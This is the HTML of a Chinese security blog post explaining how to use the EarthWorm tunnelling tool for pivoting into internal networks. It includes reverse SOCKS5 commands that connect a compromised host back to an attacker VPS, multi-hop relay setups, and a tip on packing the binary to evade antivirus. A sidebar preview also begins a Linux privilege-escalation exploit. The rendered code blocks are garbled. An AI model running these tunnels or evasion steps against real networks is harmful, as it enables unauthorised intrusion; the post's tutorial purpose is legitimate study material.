@@ -1,0 +1,274 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>EarthWorm (EW) 内网穿透工具使用指南 | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="EarthWorm (EW) 使用指南EarthWorm 是一款高性能的轻量级内网穿透工具，支持正向&#x2F;反向 SOCKS5 代理及多级转发。  1. 基础环境 核心程序：单个二进制文件（如 ew_for_Win.exe, ew_for_linux64 等）。 核心参数：通过 -s 参数指定链路模式。   2. 常用操作场景场景 A：正向 SOCKS5 代理适用情况：目标机有公网 IP，且防">
+<meta property="og:type" content="article">
+<meta property="og:title" content="EarthWorm (EW) 内网穿透工具使用指南">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="EarthWorm (EW) 使用指南EarthWorm 是一款高性能的轻量级内网穿透工具，支持正向&#x2F;反向 SOCKS5 代理及多级转发。  1. 基础环境 核心程序：单个二进制文件（如 ew_for_Win.exe, ew_for_linux64 等）。 核心参数：通过 -s 参数指定链路模式。   2. 常用操作场景场景 A：正向 SOCKS5 代理适用情况：目标机有公网 IP，且防">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/49.webp">
+<meta property="article:published_time" content="2026-04-02T07:36:13.000Z">
+<meta property="article:modified_time" content="2026-04-02T06:41:00.407Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="内网穿透">
+<meta property="article:tag" content="工具教程">
+<meta property="article:tag" content="渗透测试">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/49.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "EarthWorm (EW) 内网穿透工具使用指南",
+  "url": "https://benbenbendang.github.io/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/",
+  "image": "https://benbenbendang.github.io/img/bj/49.webp",
+  "datePublished": "2026-04-02T07:36:13.000Z",
+  "dateModified": "2026-04-02T06:41:00.407Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'EarthWorm (EW) 内网穿透工具使用指南',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/49.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">EarthWorm (EW) 内网穿透工具使用指南</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">EarthWorm (EW) 内网穿透工具使用指南</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-04-02T07:36:13.000Z" title="发表于 2026-04-02 15:36:13">2026-04-02</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-04-02T06:41:00.407Z" title="更新于 2026-04-02 14:41:00">2026-04-02</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="EarthWorm-EW-使用指南"><a href="#EarthWorm-EW-使用指南" class="headerlink" title="EarthWorm (EW) 使用指南"></a>EarthWorm (EW) 使用指南</h1><p>EarthWorm 是一款高性能的轻量级内网穿透工具，支持正向&#x2F;反向 SOCKS5 代理及多级转发。</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/04/02/g3Fp/image-20260402144048127.png" alt="image-20260402144048127"></p>
+<h2 id="1-基础环境"><a href="#1-基础环境" class="headerlink" title="1. 基础环境"></a>1. 基础环境</h2><ul>
+<li><strong>核心程序</strong>：单个二进制文件（如 <code>ew_for_Win.exe</code>, <code>ew_for_linux64</code> 等）。</li>
+<li><strong>核心参数</strong>：通过 <code>-s</code> 参数指定链路模式。</li>
+</ul>
+<hr>
+<h2 id="2-常用操作场景"><a href="#2-常用操作场景" class="headerlink" title="2. 常用操作场景"></a>2. 常用操作场景</h2><h3 id="场景-A：正向-SOCKS5-代理"><a href="#场景-A：正向-SOCKS5-代理" class="headerlink" title="场景 A：正向 SOCKS5 代理"></a>场景 A：正向 SOCKS5 代理</h3><p><strong>适用情况</strong>：目标机有公网 IP，且防火墙允许外部连接其特定端口。</p>
+<ol>
+<li><p><strong>在目标机上开启监听：</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">   ./ew -s ssocksd -l 8888</span><br><span class="line"></span><br><span class="line">1. **攻击机操作**：直接设置浏览器或代理工具（Proxifier）连接 `目标机IP:8888` 即可。</span><br><span class="line"></span><br><span class="line"><span class="comment">### 场景 B：反向 SOCKS5 代理（最常用）</span></span><br><span class="line"></span><br><span class="line">**适用情况**：目标机在内网，无法从外部访问，但它可以主动连接外网。</span><br><span class="line"></span><br><span class="line">1. **在公网 VPS 上监听（转接隧道）：**</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<h1 id="将-1080-端口收到的代理请求转发给反连-8888-端口的机器"><a href="#将-1080-端口收到的代理请求转发给反连-8888-端口的机器" class="headerlink" title="将 1080 端口收到的代理请求转发给反连 8888 端口的机器"></a>将 1080 端口收到的代理请求转发给反连 8888 端口的机器</h1><p>.&#x2F;ew -s rcsocks -l 1080 -e 8888</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">2. **在内网目标机上执行（主动回连）：**</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s rssocks -d &lt;公网VPS_IP&gt; -e 8888</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">3. **使用方式**：连接 `公网VPS_IP:1080` 即可进入内网。</span><br><span class="line"></span><br><span class="line">------</span><br><span class="line"></span><br><span class="line">## 3. 进阶：二重内网渗透</span><br><span class="line"></span><br><span class="line">### 情况 1：A主机公网可达，B主机仅A可达</span><br><span class="line"></span><br><span class="line">1. **B 主机（内网深处）**：开启正向代理。</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s ssocksd -l 9999</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">2. **A 主机（边界跳板）**：将流量转发给 B。</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s lcx_tran -l 1080 -f &lt;B主机IP&gt; -g 9999</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">3. **使用方式**：访问 `A主机IP:1080`。</span><br><span class="line"></span><br><span class="line">### 情况 2：A、B 均在内网（通过公网 VPS 中转）</span><br><span class="line"></span><br><span class="line">1. **公网 VPS**：开启监听。</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s lcx_listen -l 1080 -e 8888</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">2. **B 主机（内网深处）**：开启代理服务。</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s ssocksd -l 9999</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">3. **A 主机（中继跳板）**：打通公网与内网 B 的隧道。</span><br><span class="line"></span><br><span class="line">   </span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>.&#x2F;ew -s lcx_slave -d <VPS_IP> -e 8888 -f &lt;B主机IP&gt; -g 9999</p>
+<pre><code>
+</code></pre>
+</li>
+<li><p><strong>使用方式</strong>：访问 <code>VPS_IP:1080</code>。</p>
+</li>
+</ol>
+<hr>
+<h2 id="4-参数手册"><a href="#4-参数手册" class="headerlink" title="4. 参数手册"></a>4. 参数手册</h2><h3 id="模式说明-s"><a href="#模式说明-s" class="headerlink" title="模式说明 (-s)"></a>模式说明 (<code>-s</code>)</h3><ul>
+<li><strong>ssocksd</strong>：正向 SOCKS5 服务。</li>
+<li><strong>rcsocks</strong>：反向代理监听服务端（配合 <code>rssocks</code>）。</li>
+<li><strong>rssocks</strong>：反向代理客户端。</li>
+<li><strong>lcx_listen</strong>：中转模式，监听两个端口，打通数据流。</li>
+<li><strong>lcx_tran</strong>：中转模式，监听本地，转发至远程。</li>
+<li><strong>lcx_slave</strong>：反向中转模式，同时连接两个远程地址。</li>
+</ul>
+<h3 id="通用选项"><a href="#通用选项" class="headerlink" title="通用选项"></a>通用选项</h3><ul>
+<li><strong><code>-l</code></strong>：本地监听端口。</li>
+<li><strong><code>-d</code></strong>：远程目标 IP。</li>
+<li><strong><code>-e</code></strong>：远程目标端口。</li>
+<li><strong><code>-f</code></strong>：转发目标 IP。</li>
+<li><strong><code>-g</code></strong>：转发目标端口。</li>
+<li><strong><code>-t &lt;ms&gt;</code></strong>：设置超时时间，默认 <strong>10000ms (10秒)</strong>。</li>
+</ul>
+<hr>
+<h2 id="5-安全建议"><a href="#5-安全建议" class="headerlink" title="5. 安全建议"></a>5. 安全建议</h2><blockquote>
+<p>[!WARNING]</p>
+<ol>
+<li><strong>特征明显</strong>：由于 EW 长时间未更新，其流量特征容易被 IDS&#x2F;态势感知拦截。</li>
+<li><strong>免杀处理</strong>：二进制文件极易被杀毒软件直接清除，实战中需配合加壳或代码混淆。</li>
+<li><strong>替代方案</strong>：若环境允许，建议优先考虑 <strong>frp</strong>, <strong>nps</strong> 或 <strong>Venom</strong> 等具备加密能力的工具。</li>
+</ol>
+</blockquote>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/">https://benbenbendang.github.io/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a><a class="post-meta__tags" href="/tags/%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F/">内网穿透</a><a class="post-meta__tags" href="/tags/%E5%B7%A5%E5%85%B7%E6%95%99%E7%A8%8B/">工具教程</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/49.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/04/30/CVE-2026-31431-Copy-Fail-Linux%E5%86%85%E6%A0%B8%E6%9C%AC%E5%9C%B0%E6%8F%90%E6%9D%83%E6%BC%8F%E6%B4%9E%E9%A3%8E%E9%99%A9%E4%B8%8E%E7%BC%93%E8%A7%A3/" title="CVE-2026-31431 Copy Fail：Linux 内核本地提权漏洞风险与缓解"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/56.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">CVE-2026-31431 Copy Fail：Linux 内核本地提权漏洞风险与缓解</div></div><div class="info-2"><div class="info-item-1">CVE-2026-31431 Copy Fail：Linux 内核本地提权漏洞风险与缓解2026 年 4 月底，Linux 内核漏洞 CVE-2026-31431 公开披露，研究团队将其命名为 Copy Fail。该漏洞影响 Linux kernel 的 crypto/algif_aead 相关逻辑，攻击者在已经获得本地非特权用户执行权限的情况下，可能通过页面缓存写入链路完成本地提权，最终获得 root 权限。 需要先说明：该漏洞不是远程未授权 RCE，不能让互联网上的攻击者直接登录服务器；但它非常适合作为后渗透阶段的权限提升手段。一旦 Web 服务、CI 任务、容器、Notebook、在线判题、沙箱或普通用户账号被拿到执行权限，风险会明显放大。 exp测试 1234567891011#!/usr/bin/env python3import os as g,zlib,socket as sdef d(x):return bytes.fromhex(x)def c(f,t,c): a=s.socket(38,5,0);a.bind((&quot;aead&quot;,&quot;a...</div></div></div></a><a class="pagination-related" href="/2026/03/09/BenD%E6%B8%97%E9%80%8F%E5%B7%A5%E5%85%B7%E7%AE%B1/" title="BenD渗透测试工具箱"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/70.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">BenD渗透测试工具箱</div></div><div class="info-2"><div class="info-item-1">注：本工具箱基于One-Fox工具箱改编而来，采用他的ui和管理方法，如若侵权可联系我删除 二次开发作者 Bendan 网址：www.nbphp.cn 项目地址：链接：https://pan.quark.cn/s/dc3817eaca73 提取码：fd21  BenD 渗透测试工具箱使用方法直接双击BenD渗透测试工具箱.vbs即可启动 BenD 渗透测试工具箱展示截图 BenD 渗透测试工具箱一个基于 PyQt6 的本地渗透测试工具集启动器与管理器，聚合常用的信息收集、漏洞扫描、后渗透、免杀、抓包代理、WebShell 管理及网页工具，支持分类管理、模糊搜索、快捷键与主题配置，开箱即用。 功能概览 图形化工具管理：按分类展示，支持添加&#x2F;编辑&#x2F;删除工具 统一启动方式：支持 GUI、命令行、Python、批处理、PowerShell、Java 8&#x2F;11、网页 模糊搜索与权重排序：快速定位常用工具 快捷键绑定：为任意工具设置全局热键，一键启动 个性化设置：主题切换、背景图、退出行为、Python&#x2F;Java 路径 托盘管理与单实例保护：避免重复启...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2025/12/29/%E7%AC%AC%E5%8D%81%E4%B9%9D%E5%B1%8A%E5%85%A8%E5%9B%BD%E5%A4%A7%E5%AD%A6%E7%94%9F%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8%E7%AB%9E%E8%B5%9B%E6%9A%A8%E7%AC%AC%E4%B8%89%E5%B1%8A-%E2%80%9C%E9%95%BF%E5%9F%8E%E6%9D%AF%E2%80%9D%E7%BD%91%E6%95%B0%E6%99%BA%E5%AE%89%E5%85%A8%E5%A4%A7%E8%B5%9B%E5%88%9D%E8%B5%9BWP/" title="第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/32.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-29</div><div class="info-item-2">第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP</div></div><div class="info-2"><div class="info-item-1">                  </div></div></div></a><a class="pagination-related" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-24</div><div class="info-item-2">VulnHub靶机渗透 - WinterMute-1</div></div><div class="info-2"><div class="info-item-1">1. 端口扫描与服务探测使用 Nmap 对目标靶机进行全端口激进扫描： 1nmap -p- -sV -Pn -T5 -v -A --script=vuln 192.168.56.111     参数 含义 作用与分析    -p- 等同于 -p 1-65535 扫描全部 65535 个 TCP 端口，避免遗漏非标准端口   -sV 版本探测 识别服务名和版本号（如 Apache httpd 2.4.25），作为查找 CVE 的依据   -Pn 跳过主机发现 直接假定目标存活，防止目标丢弃 ICMP 导致误判   -T5 激进时间模板 最激进的超时配置，速度极快   -v 详细模式 实时输出发现的端口与扫描进度   -A 综合扫描 包含操作系统指纹、版本探测、默认 NSE 脚本和路由追踪   --script=vuln 运行 NSE 漏洞脚本 运行 vuln 分类的全部脚本，探测常见已知漏洞    2. Web 枚举与敏感路径发现首先访问 80 端口页面：  接着访问 3000 端口服务：  页面提示 admin 登录：  点击跟随指引：  获取到了 80 端口下的路径提示：  访...</div></div></div></a><a class="pagination-related" href="/2024/09/23/%E8%AE%B0%E4%B8%80%E4%B8%AA%E5%8F%B0%E6%B9%BE%E5%90%8C%E8%83%9E%E7%9A%84%E7%BD%91%E7%AB%99%E6%BC%8F%E6%B4%9E/" title="记一个台湾同胞的网站漏洞"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/39.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-09-23</div><div class="info-item-2">记一个台湾同胞的网站漏洞</div></div><div class="info-2"><div class="info-item-1">  后续就是看我是大陆人，直接给我否了，然后漏洞就被修复了 </div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#EarthWorm-EW-%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97"><span class="toc-number">1.</span> <span class="toc-text">EarthWorm (EW) 使用指南</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#1-%E5%9F%BA%E7%A1%80%E7%8E%AF%E5%A2%83"><span class="toc-number">1.1.</span> <span class="toc-text">1. 基础环境</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#2-%E5%B8%B8%E7%94%A8%E6%93%8D%E4%BD%9C%E5%9C%BA%E6%99%AF"><span class="toc-number">1.2.</span> <span class="toc-text">2. 常用操作场景</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%9C%BA%E6%99%AF-A%EF%BC%9A%E6%AD%A3%E5%90%91-SOCKS5-%E4%BB%A3%E7%90%86"><span class="toc-number">1.2.1.</span> <span class="toc-text">场景 A：正向 SOCKS5 代理</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%B0%86-1080-%E7%AB%AF%E5%8F%A3%E6%94%B6%E5%88%B0%E7%9A%84%E4%BB%A3%E7%90%86%E8%AF%B7%E6%B1%82%E8%BD%AC%E5%8F%91%E7%BB%99%E5%8F%8D%E8%BF%9E-8888-%E7%AB%AF%E5%8F%A3%E7%9A%84%E6%9C%BA%E5%99%A8"><span class="toc-number">2.</span> <span class="toc-text">将 1080 端口收到的代理请求转发给反连 8888 端口的机器</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#4-%E5%8F%82%E6%95%B0%E6%89%8B%E5%86%8C"><span class="toc-number">2.1.</span> <span class="toc-text">4. 参数手册</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A8%A1%E5%BC%8F%E8%AF%B4%E6%98%8E-s"><span class="toc-number">2.1.1.</span> <span class="toc-text">模式说明 (-s)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%80%9A%E7%94%A8%E9%80%89%E9%A1%B9"><span class="toc-number">2.1.2.</span> <span class="toc-text">通用选项</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#5-%E5%AE%89%E5%85%A8%E5%BB%BA%E8%AE%AE"><span class="toc-number">2.2.</span> <span class="toc-text">5. 安全建议</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas 